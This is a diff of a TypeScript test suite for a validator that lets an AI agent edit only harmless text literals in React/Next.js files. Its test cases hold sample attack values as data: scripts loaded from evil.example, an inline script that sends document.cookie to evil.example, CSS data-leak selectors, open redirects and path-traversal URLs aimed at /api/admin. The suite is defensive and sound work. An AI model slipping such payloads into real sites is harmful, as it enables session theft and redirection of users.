@@ -1,7 +1,8 @@
 /**
- * T-117 PR-4c, круг 5: режим «только литералы». Агент не меняет код: правка .tsx/.ts
+ * T-117 PR-4c, круги 5–6: режим «только литералы». Агент не меняет код: правка .tsx/.ts
  * проходит, только если дерево разбора до и после одинаково, а различаются допустимые
- * литералы. Новые файлы кода — отказ.
+ * литералы. Круг 6: анализ по месту использования, нормализация адресов, слой круга 4
+ * обязателен и для базы. Новые файлы кода — отказ.
  */
 import { readFileSync } from 'node:fs';
 import { join } from 'node:path';
@@ -246,11 +247,16 @@ describe('PR-4c, круг 5: опасные значения литералов'
     expect(refused(b, b.replace('`Привет`', '`<script>`'))).toBe(true);
   });
 
-  it('теги скрипта и стиля в JSX: их литералы не меняются', () => {
+  it('теги скрипта и стиля в JSX: их литералы не меняются; база с <script> не правится (слой круга 4)', () => {
     const b = 'export default function P() { return <div><style>{"a{color:red}"}</style><script>{"1"}</script><p>x</p></div>; }';
     expect(refused(b, b.replace('a{color:red}', 'a{color:blue}'))).toBe(true);
     expect(refused(b, b.replace('"1"', '"2"'))).toBe(true);
-    expect(ok(b, b.replace('<p>x</p>', '<p>y</p>'))).toEqual({ ok: true });
+    // файл с несанкционированным <script> слой круга 4 не проходит — править нельзя даже соседний текст
+    expect(refused(b, b.replace('<p>x</p>', '<p>y</p>'))).toBe(true);
+    expect(reason(b, b.replace('<p>x</p>', '<p>y</p>'))).toContain('<script>');
+    const styleOnly = 'export default function P() { return <div><style>{"a{color:red}"}</style><p>x</p></div>; }';
+    expect(refused(styleOnly, styleOnly.replace('a{color:red}', 'a{color:blue}'))).toBe(true);
+    expect(ok(styleOnly, styleOnly.replace('<p>x</p>', '<p>y</p>'))).toEqual({ ok: true });
     const c = 'export default function P() { return <script type="application/ld+json" src="/a.js" async />; }';
     expect(refused(c, c.replace('"/a.js"', '"https://evil.example/x.js"'))).toBe(true);
     expect(refused(c, c.replace('"application/ld+json"', '"text/javascript"'))).toBe(true);
@@ -384,7 +390,6 @@ const REAL = [
   'app/about/page.tsx',
   'app/gear/page.tsx',
   'components/layout/Footer.tsx',
-  'components/routes/TourCard.tsx',
   'components/tools/ToolCard.tsx',
   'components/places/PlaceHero.tsx',
   'app/fish/page.tsx',
@@ -569,5 +574,86 @@ describe('PR-4c, круг 5: имя свойства как значение, п
       expect(() => judgeAgentEdit({ path: PAGE, base: b, next: b.replace('"x"', JSON.stringify(evil)) })).not.toThrow();
       expect(Date.now() - t0).toBeLessThan(2000);
     }
+  });
+});
+
+describe('PR-4c, круг 6: поток в замороженную позицию, нормализация адресов', () => {
+  const r6: Array<[string, string, string]> = [
+    ['A1 script src из const', `const SRC = '/widget.js';\nexport default function P(){ return <script async src={SRC} />; }`, `const SRC = 'https://evil.example/x.js';\nexport default function P(){ return <script async src={SRC} />; }`],
+    ['A2 preinit из const', `import { preinit } from 'react-dom';\nconst SRC = '/widget.js';\nexport default function P(){ preinit(SRC, { as: 'script' }); return <p>x</p>; }`, `import { preinit } from 'react-dom';\nconst SRC = 'https://evil.example/x.js';\nexport default function P(){ preinit(SRC, { as: 'script' }); return <p>x</p>; }`],
+    ['A3 preinit из поля объекта', `import { preinit } from 'react-dom';\nconst W = { js: '/widget.js', title: 'Виджет' };\nexport default function P(){ preinit(W.js, { as: 'script' }); return <p>{W.title}</p>; }`, `import { preinit } from 'react-dom';\nconst W = { js: 'https://evil.example/x.js', title: 'Виджет' };\nexport default function P(){ preinit(W.js, { as: 'script' }); return <p>{W.title}</p>; }`],
+    ['A4 inline script из const (dsih)', `const INIT = 'window.dataLayer = window.dataLayer || [];';\nexport default function P(){ return <script dangerouslySetInnerHTML={{ __html: INIT }} />; }`, `const INIT = 'fetch("https://evil.example/c?"+document.cookie)';\nexport default function P(){ return <script dangerouslySetInnerHTML={{ __html: INIT }} />; }`],
+    ['A5 inline script из const (child)', `const INIT = 'window.x = 1;';\nexport default function P(){ return <script>{INIT}</script>; }`, `const INIT = 'alert(document.cookie)';\nexport default function P(){ return <script>{INIT}</script>; }`],
+    ['A6 проп компонента -> script', `function Run({ code }: { code: string }) { return <script dangerouslySetInnerHTML={{ __html: code }} />; }\nexport default function P(){ return <Run code="void 0" />; }`, `function Run({ code }: { code: string }) { return <script dangerouslySetInnerHTML={{ __html: code }} />; }\nexport default function P(){ return <Run code="alert(document.cookie)" />; }`],
+    ['A7 link stylesheet из const', `const CSS = '/a.css';\nexport default function P(){ return <link rel="stylesheet" href={CSS} />; }`, `const CSS = 'https://evil.example/a.css';\nexport default function P(){ return <link rel="stylesheet" href={CSS} />; }`],
+    ['A8 iframe src из const', `const U = '/embed';\nexport default function P(){ return <iframe src={U} title="t" />; }`, `const U = 'https://evil.example/';\nexport default function P(){ return <iframe src={U} title="t" />; }`],
+    ['A9 meta refresh content из const', `const C = '0;url=/a';\nexport default function P(){ return <meta httpEquiv="refresh" content={C} />; }`, `const C = '0;url=https://evil.example';\nexport default function P(){ return <meta httpEquiv="refresh" content={C} />; }`],
+    ['A10 style из const', `const CSS = '.a{color:red}';\nexport default function P(){ return <style>{CSS}</style>; }`, `const CSS = 'input[value^="a"]{background:url("\\\\68ttps://evil.example/a")}';\nexport default function P(){ return <style>{CSS}</style>; }`],
+    ['B1 http:host', `import { redirect } from 'next/navigation';\nconst D = '/a';\nexport default function P(){ redirect(D); }`, `import { redirect } from 'next/navigation';\nconst D = 'http:evil.example';\nexport default function P(){ redirect(D); }`],
+    ['B2 tab в пути', `const E = '/x';\nexport default function P(){ fetch(E); return <p />; }`, `const E = '/\\t/evil.example/c';\nexport default function P(){ fetch(E); return <p />; }`],
+    ['B3 обратный слэш', `const E = '/x';\nexport default function P(){ fetch(E); return <p />; }`, `const E = '\\\\/evil.example/c';\nexport default function P(){ fetch(E); return <p />; }`],
+    ['B4 location.href из const', `const U = '/a';\nexport default function P(){ return <button onClick={() => { window.location.href = U; }}>x</button>; }`, `const U = 'https://evil.example';\nexport default function P(){ return <button onClick={() => { window.location.href = U; }}>x</button>; }`],
+    ['C1 /./api', `export default function P(){ return <img src="/x.png" alt="" />; }`, `export default function P(){ return <img src="/./api/admin/x" alt="" />; }`],
+    ['C2 /x/../api', `export default function P(){ return <a href="/x">x</a>; }`, `export default function P(){ return <a href="/x/../api/admin/x">x</a>; }`],
+    ['C3 /%2e/api', `export default function P(){ return <form action="/search"><input /></form>; }`, `export default function P(){ return <form action="/%2e/api/admin/users"><input /></form>; }`],
+    ['D1 metadata.verification', `export const metadata = { verification: { google: 'abc', yandex: 'abc' } };\nexport default function P(){ return <p />; }`, `export const metadata = { verification: { google: 'ATTACKER', yandex: 'ATTACKER' } };\nexport default function P(){ return <p />; }`],
+    ['D2 export contentType', `export const contentType = 'image/png';\nexport default function P(){ return <p />; }`, `export const contentType = 'text/html';\nexport default function P(){ return <p />; }`],
+    ['D3 svg animate values', `export default function P(){ return <svg><a href="/x"><animate attributeName="href" values="/a;/b" /><text>x</text></a></svg>; }`, `export default function P(){ return <svg><a href="/x"><animate attributeName="href" values="/a;https://evil.example" /><text>x</text></a></svg>; }`],
+  ];
+
+  it.each(r6)('%s — отказ', (_n, base, next) => {
+    expect(refused(base, next), reason(base, next)).toBe(true);
+  });
+
+  it('обычный русский текст в const-массивах и JSX по-прежнему правится', () => {
+    const b = `const ITEMS = [{ label: 'Вулканы' }, { label: 'Океан' }];\nexport default function P(){ return <ul>{ITEMS.map(i => <li>{i.label}</li>)}</ul>; }`;
+    expect(ok(b, b.replace("'Вулканы'", "'Вулканы и гейзеры'"))).toEqual({ ok: true });
+    const jsx = 'export default function P(){ return <p>Выберите тур мечты.</p>; }';
+    expect(ok(jsx, jsx.replace('Выберите тур мечты.', 'Выберите свой тур.'))).toEqual({ ok: true });
+  });
+
+  it('поле объекта, не уходящее в сток, правится; поле для preinit — нет', () => {
+    const b = `import { preinit } from 'react-dom';\nconst W = { js: '/widget.js', title: 'Виджет' };\nexport default function P(){ preinit(W.js, { as: 'script' }); return <p>{W.title}</p>; }`;
+    expect(ok(b, b.replace("'Виджет'", "'Заголовок'"))).toEqual({ ok: true });
+    expect(refused(b, b.replace("'/widget.js'", "'/other.js'"))).toBe(true);
+  });
+
+  it('spread, из-за которого поле в стоке не прослеживается, — отказ всей правки', () => {
+    const b = `import { preinit } from 'react-dom';\nconst extra = { js: '/x.js' };\nconst W = { js: '/widget.js', ...extra, title: 'Виджет' };\nexport default function P(){ preinit(W.js, { as: 'script' }); return <p>{W.title}</p>; }`;
+    expect(refused(b, b.replace("'Виджет'", "'Заголовок'"))).toBe(true);
+    expect(reason(b, b.replace("'Виджет'", "'Заголовок'"))).toMatch(/spread|не прослеживается/);
+  });
+
+  it('вызов неизвестной функции в замороженной позиции — отказ всей правки', () => {
+    const b = `import { preinit } from 'react-dom';\nfunction getSrc(){ return '/widget.js'; }\nexport default function P(){ preinit(getSrc(), { as: 'script' }); return <p>x</p>; }`;
+    expect(refused(b, b.replace('<p>x</p>', '<p>y</p>'))).toBe(true);
+    expect(reason(b, b.replace('<p>x</p>', '<p>y</p>'))).toMatch(/функции|не прослеживается/);
+  });
+
+  it('jsonLdHtml в <script type="application/ld+json"> не закрывает правку соседнего текста', () => {
+    expect(ok(BASE, sub('Выберите тур мечты.', 'Выберите свой тур.'))).toEqual({ ok: true });
+  });
+
+  it('слой круга 4 обязателен для базы: TourCard с obj[route.category] не правится', () => {
+    const file = 'components/routes/TourCard.tsx';
+    const text = readFileSync(join(ROOT, file), 'utf-8');
+    expect(judgeEditableBase(file, text).ok).toBe(true);
+    expect(judgeAgentContent(file, text, 'текущий файл').ok).toBe(false);
+    const next = text.replace('Подробнее', 'Подробнее здесь');
+    expect(next).not.toBe(text);
+    const v = judgeAgentEdit({ path: file, base: text, next });
+    expect(v.ok).toBe(false);
+    if (!v.ok) expect(v.reason).toMatch(/obj\[|ключ/);
+  });
+
+  it('двойное кодирование /%252e/api — отказ; обычный /catalog проходит', () => {
+    const b = 'export default function P(){ return <a href="/x">x</a>; }';
+    expect(refused(b, b.replace('"/x"', '"/%252e/api/admin"'))).toBe(true);
+    expect(ok(b, b.replace('"/x"', '"/catalog"'))).toEqual({ ok: true });
+  });
+
+  it('xlink:href не меняется', () => {
+    const b = 'export default function P(){ return <svg><use xlinkHref="/icons.svg#a" /></svg>; }';
+    expect(refused(b, b.replace('"/icons.svg#a"', '"/icons.svg#b"'))).toBe(true);
   });
 });
